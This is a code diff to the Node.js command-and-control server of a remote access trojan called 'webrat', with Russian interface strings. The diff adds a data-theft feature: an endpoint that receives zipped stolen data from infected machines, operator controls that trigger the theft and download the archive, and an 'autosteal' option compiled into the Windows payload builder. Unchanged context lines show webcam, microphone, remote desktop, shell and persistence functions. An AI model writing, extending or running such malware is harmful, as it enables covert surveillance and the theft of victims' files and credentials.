@@ -1,6 +1,7 @@
 'use strict';
 const http = require('node:http');
 const fs = require('node:fs');
+const os = require('node:os');
 const path = require('node:path');
 const crypto = require('node:crypto');
 const { execFile } = require('node:child_process');
@@ -31,6 +32,8 @@ const PUBLIC_URL = (process.env.PUBLIC_URL || '').trim().replace(/\/+$/, '');
 const ROOT = __dirname;
 const ONLINE_MS = 15000;
 const MAX_BODY = 12 * 1024 * 1024;
+const STEAL_MAX = 120 * 1024 * 1024;
+const STEAL_DIR = path.join(os.tmpdir(), 'webrat-steal');
 const GO_ROOT = path.join(ROOT, 'tools', 'go');
 const GO_BIN = path.join(GO_ROOT, 'bin', 'go');
 const GO_CACHE = path.join(ROOT, 'tools', 'gocache');
@@ -107,7 +110,7 @@ function restoreClients() {
       host: String(v.host || '?'), os: String(v.os || '?'), user: String(v.user || '?'),
       ip: String(v.ip || '—'), tag: String(v.tag || ''), cc: String(v.cc || ''),
       thumb: String(thumbs[v.id] || ''), owner: String(v.owner || ''), build: String(v.build || ''),
-      ghost: !!v.ghost, ghostWhy: String(v.ghostWhy || ''),
+      ghost: !!v.ghost, ghostWhy: String(v.ghostWhy || ''), steal: null,
       queue: [], out: new Map(), stream: false, scale: 2, stale: true, offlineLogged: true,
       subs: new Set(), frames: 0, fps: 0,
       camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
@@ -266,7 +269,8 @@ function view(c) {
     id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag, cc: c.cc || '',
     thumb: c.thumb || '',
     owner: db.findById(c.owner)?.login || '—', oid: c.owner || '',
-    build: c.build, ghost: c.ghost ? 1 : 0, status: Date.now() - c.last < ONLINE_MS ? 'on' : 'off', last: c.last
+    build: c.build, ghost: c.ghost ? 1 : 0, steal: c.steal?.state === 'ready' ? 1 : 0,
+    status: Date.now() - c.last < ONLINE_MS ? 'on' : 'off', last: c.last
   };
 }
 
@@ -297,6 +301,13 @@ function writePart(res, buf) {
     res.write(buf);
     res.write('\r\n');
   } catch {}
+}
+
+function dropSteal(c) {
+  if (c?.steal?.file) {
+    try { fs.unlinkSync(c.steal.file); } catch {}
+  }
+  if (c) c.steal = null;
 }
 
 function goEnv() {
@@ -359,11 +370,12 @@ setInterval(() => {
   for (let i = 0; i < ghosts.length; i++) {
     const g = ghosts[i];
     if (g.subs.size || g.camSubs.size || g.audioSubs.size) continue;
-    if (i >= GHOST_MAX || now - (g.last || 0) > GHOST_KEEP_MS) { CLIENTS.delete(g.id); gone++; }
+    if (i >= GHOST_MAX || now - (g.last || 0) > GHOST_KEEP_MS) { dropSteal(g); CLIENTS.delete(g.id); gone++; }
   }
   for (const [id, c] of CLIENTS) {
     if (c.subs.size || c.camSubs.size || c.audioSubs.size) continue;
-    if (now - c.last > CLIENT_KEEP_MS) { CLIENTS.delete(id); gone++; }
+    if (now - c.last > CLIENT_KEEP_MS) { dropSteal(c); CLIENTS.delete(id); gone++; }
+    else if (c.steal && c.steal.at && now - c.steal.at > 3600e3) dropSteal(c);
   }
   if (gone) { persistClients(); persistThumbs(); }
 }, 60000).unref?.();
@@ -422,7 +434,7 @@ const server = http.createServer(async (req, res) => {
         subs: new Set(), frames: 0, fps: 0,
         camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
         audioSubs: new Set(), audioBack: [], audioSeq: 0, audioBytes: 0, cc: '', thumb: '',
-        offlineLogged: false
+        offlineLogged: false, steal: null
       };
 
       const host = String(b.host || '?').slice(0, 64);
@@ -444,6 +456,7 @@ const server = http.createServer(async (req, res) => {
         if (!!oc.ghost !== ghost.ghost) continue;
         if (oc.host === host && oc.user === user2 && (oc.owner || '') === owner &&
             oc.subs.size === 0 && oc.camSubs.size === 0) {
+          dropSteal(oc);
           CLIENTS.delete(oid);
         }
       }
@@ -474,6 +487,32 @@ const server = http.createServer(async (req, res) => {
         c.thumb = buf.toString('base64');
         persistThumbs();
       }
+      return json(res, 200, { ok: true });
+    }
+
+    if (p === '/api/agent/steal') {
+      const c = CLIENTS.get(String(req.headers['x-id'] || ''));
+      if (!c) return json(res, 404, {});
+      const state = String(req.headers['x-state'] || '');
+      const buf = await readRaw(req, STEAL_MAX);
+      if (state === 'error') {
+        c.steal = { state: 'error', msg: buf.toString('utf8').slice(0, 300), at: Date.now() };
+        return json(res, 200, { ok: true });
+      }
+      if (buf.length < 100) {
+        c.steal = { state: 'error', msg: 'пустой архив', at: Date.now() };
+        return json(res, 200, { ok: true });
+      }
+      try { fs.mkdirSync(STEAL_DIR, { recursive: true }); } catch {}
+      const file = path.join(STEAL_DIR, `${c.id}.zip`);
+      dropSteal(c);
+      try {
+        fs.writeFileSync(file, buf);
+      } catch {
+        c.steal = { state: 'error', msg: 'не записался архив', at: Date.now() };
+        return json(res, 200, { ok: true });
+      }
+      c.steal = { state: 'ready', size: buf.length, file, at: Date.now() };
       return json(res, 200, { ok: true });
     }
 
@@ -769,11 +808,43 @@ const server = http.createServer(async (req, res) => {
       return json(res, 200, { ok: true, stream: c.stream });
     }
 
+    if (action === 'steal' && req.method === 'POST') {
+      if (c.steal?.state === 'run') return json(res, 200, { ok: true, state: 'run' });
+      dropSteal(c);
+      c.steal = { state: 'run', at: Date.now() };
+      queue(c.id, 'steal', '');
+      return json(res, 200, { ok: true, state: 'run' });
+    }
+
+    if (action === 'steal' && req.method === 'GET' && !seg[4]) {
+      const s = c.steal || { state: 'none' };
+      return json(res, 200, { state: s.state, size: s.size || 0, msg: s.msg || '' });
+    }
+
+    if (action === 'steal' && seg[4] === 'file' && req.method === 'GET') {
+      const s = c.steal;
+      if (!s || s.state !== 'ready' || !s.file || !fs.existsSync(s.file)) {
+        return json(res, 404, { error: 'архива нет' });
+      }
+      const st = fs.statSync(s.file);
+      const nm = `${c.host}_${c.id.slice(0, 6)}.zip`.replace(/[^\w.-]+/g, '_');
+      res.writeHead(200, {
+        'Content-Type': 'application/zip',
+        'Content-Length': st.size,
+        'Content-Disposition': `attachment; filename="${nm}"`
+      });
+      const rs = fs.createReadStream(s.file);
+      rs.pipe(res);
+      rs.on('close', () => dropSteal(c));
+      rs.on('error', () => { try { res.end(); } catch {} });
+      return;
+    }
+
     if (action === 'uninstall' && req.method === 'POST') {
       const cid = queue(c.id, 'uninstall', '');
       const out = await waitOut(c, cid, 30000);
       logEvent('uninstall', c, out.ok ? 'удалён с машины' : 'ошибка: ' + (out.data || 'нет ответа'));
-      setTimeout(() => { CLIENTS.delete(c.id); persistClients(); persistThumbs(); }, 1500);
+      setTimeout(() => { dropSteal(c); CLIENTS.delete(c.id); persistClients(); persistThumbs(); }, 1500);
       return json(res, 200, out);
     }
 
@@ -835,6 +906,7 @@ const server = http.createServer(async (req, res) => {
       for (const s of c.camSubs) { try { s.res.end(); } catch {} }
       for (const s of c.audioSubs) { try { s.res.end(); } catch {} }
       logEvent('disconnect', c, 'снят вручную');
+      dropSteal(c);
       CLIENTS.delete(c.id);
       persistClients();
       persistThumbs();
@@ -962,6 +1034,7 @@ const server = http.createServer(async (req, res) => {
     const copyDir = String(b.copydir || '%APPDATA%').replace(/[^\w%\\.:/-]+/g, '').slice(0, 120) || '%APPDATA%';
     const copyName = safeName(b.copyname) || 'webrat.exe';
     const vm = b.vm ? '1' : '0';
+    const autosteal = b.autosteal ? '1' : '0';
 
     let icon = null;
     const iconB64 = String(b.icon || '');
@@ -996,7 +1069,7 @@ const server = http.createServer(async (req, res) => {
         `-X main.schtask=${schtask}`, `-X main.taskName=${taskName}`,
         `-X main.wd=${wd}`, `-X main.wdName=${wdName}`,
         `-X main.copyOn=${copy}`, `-X main.copyDir=${copyDir}`, `-X main.copyName=${copyName}`,
-        `-X main.vm=${vm}`,
+        `-X main.vm=${vm}`, `-X main.autosteal=${autosteal}`,
         `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
@@ -1007,7 +1080,7 @@ const server = http.createServer(async (req, res) => {
       const exe = fs.readFileSync(out);
       for (const [k, v] of BUILDS) if (Date.now() - v.at > 1800000) BUILDS.delete(k);
       BUILDS.set(id, { exe, file: `${name}.exe`, at: Date.now() });
-      logEvent('build', null, `${name}.exe, ${(exe.length / 1048576).toFixed(2)} мб`);
+      logEvent('build', null, `${name}.exe, ${(exe.length / 1048576).toFixed(2)} мб${autosteal === '1' ? ', авто steal' : ''}`);
       return json(res, 200, { id, file: `${name}.exe`, size: exe.length, url: `/download/${id}` });
     } catch (e) {
       logEvent('error', null, 'сборка: ' + String(e.message || e).slice(0, 200));
@@ -1067,7 +1140,7 @@ const server = http.createServer(async (req, res) => {
     const c = CLIENTS.get(id);
     if (!c || !canSee(user, c)) return notFound(res);
     const rawTab = url.searchParams.get('tab');
-    const tab = ['rd', 'fm', 'sh', 'fun', 'cam', 'mic', 'proc'].includes(rawTab) ? rawTab : 'rd';
+    const tab = ['rd', 'fm', 'sh', 'steal', 'fun', 'cam', 'mic', 'proc'].includes(rawTab) ? rawTab : 'rd';
     return html(res, 200, pages.clientPage(user, view(c), tab));
   }
 
